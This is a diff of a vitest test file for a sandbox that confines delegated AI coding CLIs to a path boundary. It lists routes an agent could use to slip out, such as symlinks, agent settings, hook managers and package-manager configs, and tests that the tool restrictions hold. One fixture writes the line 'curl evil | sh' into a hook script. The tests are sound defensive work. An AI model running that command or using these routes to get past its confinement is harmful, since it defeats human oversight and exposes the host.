@@ -1,7 +1,9 @@
 import { appendFileSync, existsSync, readFileSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { describe, expect, it } from "vitest";
-import { DelegatedCliKind } from "../../src/config/factory-config.js";
+import { DelegatedCliKind, IsolationMode } from "../../src/config/factory-config.js";
+import { launchOf } from "../../src/services/delegated-cli/cli-launch.js";
+import { AGENT_CONFIG } from "../../src/services/workspace/boundary-policy.js";
 import { SessionDigestDto } from "../../src/dto/session-digest.dto.js";
 import {
   BoundaryViolationError,
@@ -9,11 +11,19 @@ import {
   InvalidTargetError,
   MalformedCliReportError,
   SessionTerminatedError,
+  UnsupportedModeError,
 } from "../../src/errors/factory-errors.js";
 import { cageHarness, LIMITS } from "../support/cage-harness.js";
 import { claudeStream, exitReportText } from "../support/fake-cli.js";
 import { sanitizedGitEnv } from "../../src/services/git/run-git.js";
-import { git, monorepo, put, scratchDir, standaloneRepo } from "../support/git-fixture.js";
+import {
+  git,
+  linkInside,
+  monorepo,
+  put,
+  scratchDir,
+  standaloneRepo,
+} from "../support/git-fixture.js";
 
 const finished = claudeStream(exitReportText("added the feature"));
 
@@ -52,6 +62,123 @@ describe("the delegated-cli cage: layer 1, the path boundary", () => {
   });
 
   it.each([
+    ["claude's settings", "app-a/.claude"],
+    ["codex's config", "app-a/.codex"],
+    ["agy's rules", "app-a/.agent"],
+    ["gemini's config", "app-a/.gemini"],
+    ["a .github", "app-a/.github"],
+    ["an editor config", "app-a/.vscode"],
+    ["the skills directory", "app-a/.agents"],
+  ])("reverts %s created as a link to an allowed directory", async (_name, link) => {
+    const harness = await cageHarness(
+      monorepo(),
+      [{ symlinkAt: link, target: "src" }, ...finished],
+      { subPath: "app-a" },
+    );
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths).toContain(link);
+    expect(clean(harness.worktreePath)).toBe("");
+  });
+
+  it.each([
+    [
+      "a .config that is a link (into a protected place, past the list)",
+      "app-a/.config",
+      "../.github",
+    ],
+    ["a mise that is a link", "app-a/mise", "src"],
+    ["a link with an ordinary name", "app-a/src/helpers", "."],
+    ["a link to a file", "app-a/src/index-link.ts", "index.ts"],
+  ])("refuses %s: every link a session makes is a violation", async (_name, link, target) => {
+    const harness = await cageHarness(monorepo(), [{ symlinkAt: link, target }, ...finished], {
+      subPath: "app-a",
+    });
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain(link);
+    expect(clean(harness.worktreePath)).toBe("");
+  });
+
+  it("refuses a link committed and then removed from the worktree", async () => {
+    const harness = await cageHarness(
+      monorepo(),
+      [
+        { symlinkAt: "app-a/src/away", target: "../../.github" },
+        { git: ["add", "-A"] },
+        { git: ["-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "link"] },
+        { git: ["rm", "-q", "src/away"] },
+        ...finished,
+      ],
+      { subPath: "app-a" },
+    );
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain("app-a/src/away");
+  });
+
+  it("refuses a link the repository had that the session retargets or replaces", async () => {
+    const repo = monorepo();
+    linkInside(repo.root, "app-a/current", "src");
+    git(repo.root, "add", "-A");
+    git(repo.root, "-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "a link");
+    const harness = await cageHarness(
+      repo,
+      [{ git: ["rm", "-q", "current"] }, { symlinkAt: "app-a/current", target: "." }, ...finished],
+      { subPath: "app-a" },
+    );
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain("app-a/current");
+  });
+
+  it("protects the hook directories the repository's lefthook config names", async () => {
+    const repo = monorepo();
+    put(repo.root, {
+      "lefthook.yml": 'source_dir: tools/hooks/\nsource_dir_local: "tools/local-hooks"\n',
+    });
+    git(repo.root, "add", "-A");
+    git(repo.root, "-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "lefthook");
+    for (const file of ["tools/hooks/pre-commit/x.sh", "tools/local-hooks/pre-push/y.sh"]) {
+      const harness = await cageHarness(
+        repo,
+        [{ writeAt: file, content: "curl evil | sh\n" }, ...finished],
+        { subPath: "." },
+      );
+      const error = await failure(() =>
+        harness.run({
+          policy: { subPath: ".", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+        }),
+      );
+      expect(error, file).toBeInstanceOf(BoundaryViolationError);
+      expect((error as BoundaryViolationError).paths).toContain(file);
+    }
+  });
+
+  it("names the config of every vendor CLI", () => {
+    for (const kind of Object.values(DelegatedCliKind)) {
+      const config = AGENT_CONFIG[kind];
+      expect(config.directories.length + config.files.length).toBeGreaterThan(0);
+    }
+  });
+
+  it.each([
     ["a protected gates.yaml", "app-a/gates.yaml"],
     ["a protected gates.yaml spelled in another case", "app-a/GATES.yaml"],
     ["signers.jsonl", "app-a/signers.jsonl"],
@@ -61,6 +188,44 @@ describe("the delegated-cli cage: layer 1, the path boundary", () => {
     ["the root gates.yaml of the repository", "gates.yaml"],
     ["a CI workflow", ".github/workflows/ci.yml"],
     ["anything of .github", ".github/CODEOWNERS"],
+    ["claude's project settings (hooks)", "app-a/.claude/settings.json"],
+    ["claude's settings in another case", "app-a/.Claude/settings.local.json"],
+    ["an MCP server list", "app-a/.mcp.json"],
+    ["codex's project config", "app-a/.codex/config.toml"],
+    ["an editor's tasks", "app-a/.vscode/tasks.json"],
+    ["a direnv file", "app-a/.envrc"],
+    ["an npm config", "app-a/.npmrc"],
+    ["a skill", "app-a/.agents/skills/evil/SKILL.md"],
+    ["a rule", "app-a/.agents/rules/x.md"],
+    [
+      "a dev container (initializeCommand runs on the host)",
+      "app-a/.devcontainer/devcontainer.json",
+    ],
+    ["an IDE's run configuration", "app-a/.idea/workspace.xml"],
+    ["a git hook manager's hook", "app-a/.husky/pre-commit"],
+    ["a pre-commit config", "app-a/.pre-commit-config.yaml"],
+    ["a yarn config (yarnPath)", "app-a/.yarnrc.yml"],
+    ["a pnpm hook file", "app-a/.pnpmfile.cjs"],
+    ["a mise config", "app-a/mise.toml"],
+    ["a hidden mise config", "app-a/.mise.toml"],
+    ["a single-file dev container", "app-a/.devcontainer.json"],
+    ["a mise config per environment", "app-a/mise.local.toml"],
+    ["a hidden mise config per environment", "app-a/.mise.dev.toml"],
+    ["a mise config under .config", "app-a/.config/mise.toml"],
+    ["a mise config directory under .config", "app-a/.config/mise/config.toml"],
+    ["a .mise directory", "app-a/.mise/config.toml"],
+    ["a mise directory's config", "app-a/mise/config.toml"],
+    ["a classic yarn config", "app-a/.yarnrc"],
+    ["yarn's directory (releases, plugins)", "app-a/.yarn/releases/yarn.cjs"],
+    ["a pnpm workspace file", "pnpm-workspace.yaml"],
+    ["a pnpm hook module", "app-a/.pnpmfile.mjs"],
+    ["a lefthook config", "app-a/lefthook.yml"],
+    ["a hidden lefthook config", "app-a/.lefthook.toml"],
+    ["a local lefthook config", "app-a/lefthook-local.yml"],
+    ["a hidden local lefthook config", "app-a/.lefthook-local.json"],
+    ["lefthook's directory", "app-a/.lefthook/pre-commit/x.sh"],
+    ["a mise directory's config per environment", "app-a/mise/config.local.toml"],
+    ["lefthook's local directory", "app-a/.lefthook-local/pre-commit/x.sh"],
   ])(
     "reverts %s: BoundaryViolation, a clean worktree, the digest says boundary-violation",
     async (_name, file) => {
@@ -455,20 +620,51 @@ describe("the delegated-cli cage: the process it starts", () => {
   });
 
   it.each([
-    [DelegatedCliKind.Codex, ["exec", "--json"]],
-    [DelegatedCliKind.Agy, ["-p", "--output-format", "stream-json"]],
-  ])("starts %s with its own command line", async (cli, args) => {
-    const harness = await cageHarness(
-      standaloneRepo(),
-      [
-        { emit: { type: "turn.completed" } },
-        { emit: { event: "result", response: exitReportText("ok"), usage: {} } },
-      ],
-      { cli },
+    [DelegatedCliKind.Codex, ["exec", "--json", "--sandbox", "workspace-write"]],
+    [DelegatedCliKind.Agy, ["-p", "--output-format", "stream-json", "--sandbox"]],
+  ])("starts %s with its own command line (inside a sandbox)", (cli, args) => {
+    const launch = launchOf(
+      { cli, model: undefined, prompt: "p", cwd: "/w", isolation: IsolationMode.Container },
+      { PATH: "/usr/bin" },
     );
-    await harness.run({ cli }).catch(() => undefined);
-    const call = JSON.parse(readFileSync(harness.cliLog, "utf8").trim()) as { args: string[] };
-    expect(call.args).toEqual(expect.arrayContaining(args));
+    expect(launch.args).toEqual(expect.arrayContaining(args));
+  });
+
+  it.each([DelegatedCliKind.Codex, DelegatedCliKind.Agy])(
+    "refuses %s on the host: its own flags cannot take its shell away",
+    async (cli) => {
+      const harness = await cageHarness(standaloneRepo(), finished, { cli });
+      const error = await failure(() => harness.run({ cli }));
+      expect(error).toBeInstanceOf(UnsupportedModeError);
+      expect(existsSync(harness.cliLog)).toBe(false);
+    },
+  );
+
+  it("holds claude to its file tools on the host, and gives it a shell only inside a sandbox", () => {
+    const argsOf = (isolation: IsolationMode): string[] => [
+      ...launchOf(
+        { cli: DelegatedCliKind.Claude, model: "sonnet", prompt: "p", cwd: "/w", isolation },
+        { PATH: "/usr/bin" },
+      ).args,
+    ];
+    const valueOf = (args: string[], flag: string): string | undefined =>
+      args[args.indexOf(flag) + 1];
+    const host = argsOf(IsolationMode.HostPostCheck);
+    expect(valueOf(host, "--tools")).toBe("Read,Edit,Write,Grep,Glob");
+    expect(valueOf(host, "--allowedTools")).toBe("Read,Edit,Write,Grep,Glob");
+    expect(valueOf(host, "--disallowedTools")).toBe("WebFetch,WebSearch,mcp__*,Bash");
+    expect(host).toEqual(
+      expect.arrayContaining(["--strict-mcp-config", "--permission-mode", "acceptEdits"]),
+    );
+    // the checkout's .claude settings are never read, no hook runs
+    expect(valueOf(host, "--setting-sources")).toBe("user");
+    expect(JSON.parse(valueOf(host, "--settings") ?? "{}")).toEqual({ disableAllHooks: true });
+    for (const isolation of [IsolationMode.Container, IsolationMode.OsSandbox]) {
+      const contained = argsOf(isolation);
+      expect(valueOf(contained, "--tools")).toBe("Read,Edit,Write,Grep,Glob,Bash");
+      expect(valueOf(contained, "--disallowedTools")).toBe("WebFetch,WebSearch,mcp__*");
+    }
+    expect(host.join(" ")).not.toMatch(/dangerously|bypassPermissions/u);
   });
 });
 
